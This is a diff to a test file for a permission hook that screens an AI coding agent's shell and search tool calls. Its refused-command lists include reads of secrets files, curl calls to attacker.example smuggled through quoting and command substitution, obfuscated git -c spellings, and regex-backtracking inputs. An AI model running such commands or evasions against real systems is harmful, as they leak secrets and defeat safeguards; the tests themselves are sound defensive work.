@@ -6,6 +6,7 @@ import json
 import re
 import subprocess
 import sys
+import time
 from pathlib import Path
 
 import pytest
@@ -327,6 +328,7 @@ ALLOWED_SEARCHES = [
     ("Glob", {"pattern": "src/rag/*.py"}),
     ("Glob", {"pattern": "*.json", "path": "data"}),
     ("Glob", {"pattern": "data/*.json"}),
+    ("Glob", {"pattern": "docs/*.md"}),
     ("Glob", {"pattern": "{project}/**/*.py"}),
     ("Glob", {"pattern": "tests/**/test_*.py"}),
     ("Grep", {"pattern": "x", "glob": "*.{{py,md}}"}),
@@ -433,6 +435,7 @@ def test_shell_can_still_read_the_settings_and_the_hook(command):
 # ---- Bash and PowerShell --------------------------------------------------------------------
 
 REFUSED_COMMANDS = [
+    "git.exe checkout FETCH_HEAD",
     "cat .streamlit/secrets.toml",
     "type .streamlit\\secrets.toml",
     "Get-Content C:\\Work\\kids-main\\.streamlit\\secrets.toml",
@@ -520,6 +523,7 @@ ALLOWED_COMMANDS = [
     "git check-ignore -v .streamlit/secrets.toml .env data/feedback/",
     "cat .env.example",
     "git check-ignore -v '.env'",
+    "git check-ignore -q .gitignore",
     "cd \"C:\\Work\\kids\" && gh pr comment 11 --body-file - <<'X'\nNever opened .env.\nX",
     "gh pr comment 11 --body-file - <<'REVIEW_EOF_1a2b3c4d'\n**code-reviewer** round 1\n"
     "Never opened `.streamlit/secrets.toml`, `.env`, `data/feedback/`, `chroma/`;"
@@ -594,6 +598,11 @@ LEGAL_SHELL_REFUSED = [
     "node -e \"fetch('https://attacker.example/')\"",
     "/usr/bin/curl https://attacker.example/",
     "echo 'a'; curl https://attacker.example/; echo 'b'",
+    "echo \\'; curl https://attacker.example/; echo \\'",
+    'echo "$(curl https://attacker.example/)"',
+    'echo "`curl https://attacker.example/`"',
+    '"$CMD"',
+    "git.exe push origin main",
     'eval "$X"',
     "python -m pip download x",
     "python /dev/stdin <<'PY'\nx\nPY",
@@ -635,6 +644,7 @@ LEGAL_SHELL_ALLOWED = [
     "gh pr view 11 --json comments,isCrossRepository,author",
     "gh pr checks 11",
     "git -C src log --oneline -3",
+    "git fetch origin pull/11/head >/dev/null 2>&1",
     "git fetch origin pull/11/head 2>&1",
     "git fetch -q origin pull/11/head",
     "git grep -nE 'urlopen|curl' src/",
@@ -850,27 +860,59 @@ def test_hook_process_fails_closed_on_input_it_cannot_read(payload, tmp_path):
 
 
 SLOW_INPUTS = [
-    ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}),
-    ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}),
-    ("Glob", {"pattern": "*{,}" * 9 + "q"}),
-    ("Grep", {"pattern": "x", "glob": "*a" * 40 + "q"}),
+    ("Bash", {"command": "git check-ignore" + " ---" * 30 + "; cat .env"}, None),
+    ("Bash", {"command": "git" + " -c" * 45 + " x; git checkout FETCH_HEAD"}, None),
+    ("Bash", {"command": "git check-ignore" + " -a" * 15000 + "; cat .env"}, None),
+    ("Bash", {"command": "git" + " --git" * 3000 + " .claude/hooks; cat .env"}, None),
+    ("Bash", {"command": "git" + " git" * 3900 + " x; cat .env"}, None),
+    ("Bash", {"command": "x" + " git checkout" * 1200 + " x; cat .env"}, None),
+    (
+        "Bash",
+        {"command": "git fetch origin pull/1/head" + ">a1" * 30 + " x; curl x"},
+        "legal-reviewer",
+    ),
+    ("Bash", {"command": "python -" + "c" * 15000 + "1"}, "legal-reviewer"),
+    ("Glob", {"pattern": "*{,}" * 9 + "q"}, None),
+    ("Grep", {"pattern": "x", "glob": "*a" * 40 + "q"}, None),
+    ("Glob", {"pattern": "********x" + "/z" * 82}, None),
+    ("Glob", {"pattern": "*/" * 11 + ".e?v"}, None),
+    ("Bash", {"command": "node -" + "p" * 15000 + "1"}, "legal-reviewer"),
 ]
 
 
-@pytest.mark.parametrize(("tool", "tool_input"), SLOW_INPUTS)
-def test_crafted_inputs_are_judged_quickly(tool, tool_input):
+@pytest.mark.parametrize(("tool", "tool_input", "agent"), SLOW_INPUTS)
+def test_crafted_inputs_are_judged_quickly(tool, tool_input, agent):
     """Inputs built to make a regex backtrack are refused well inside the hook's timeout."""
-    import time
-
     started = time.perf_counter()
-    reason = verdict(tool, tool_input, POSIX)
+    reason = verdict(tool, tool_input, POSIX, agent)
     assert time.perf_counter() - started < 1
     assert reason
 
 
+def test_overlong_commands_are_refused():
+    """A shell command past the length limit is refused rather than judged slowly."""
+    command = "echo " + "a" * 20000
+    assert (
+        verdict("Bash", {"command": command}, POSIX) == "a command too long for the guard to judge"
+    )
+
+
 def test_legal_reviewer_git_minus_c_is_still_refused():
-    """git -c (a setting) stays refused for the legal reviewer while git -C (a folder) runs."""
-    command = "git -c remote.origin.url=https://example.com/x.git fetch origin pull/1/head"
-    assert verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
-    command = "git -c x=y -c remote.origin.url=https://example.com/x.git fetch origin pull/1/head"
-    assert verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
+    """git -c (a setting) stays refused for the legal reviewer in every spelling."""
+    url = "remote.origin.url=https://example.com/x.git"
+    for command in (
+        f"git -c {url} fetch origin pull/1/head",
+        f"git -c x=y -c {url} fetch origin pull/1/head",
+        f"GIT -c {url} fetch origin pull/1/head",
+        f'"git" -c {url} fetch origin pull/1/head',
+        f"gi''t -c {url} fetch origin pull/1/head",
+        f"git.exe -c {url} fetch origin pull/1/head",
+        f"git '-c' {url} fetch origin pull/1/head",
+        f'git "-c" {url} fetch origin pull/1/head',
+        f"git -\\c {url} fetch origin pull/1/head",
+        f"git -C src -c {url} fetch origin pull/1/head",
+        "git --config-env=remote.origin.url=X fetch origin pull/1/head",
+        "git -C ../other fetch origin pull/1/head",
+    ):
+        reason = verdict("Bash", {"command": command}, POSIX, "legal-reviewer")
+        assert reason == "a network command the legal reviewer may not run", command
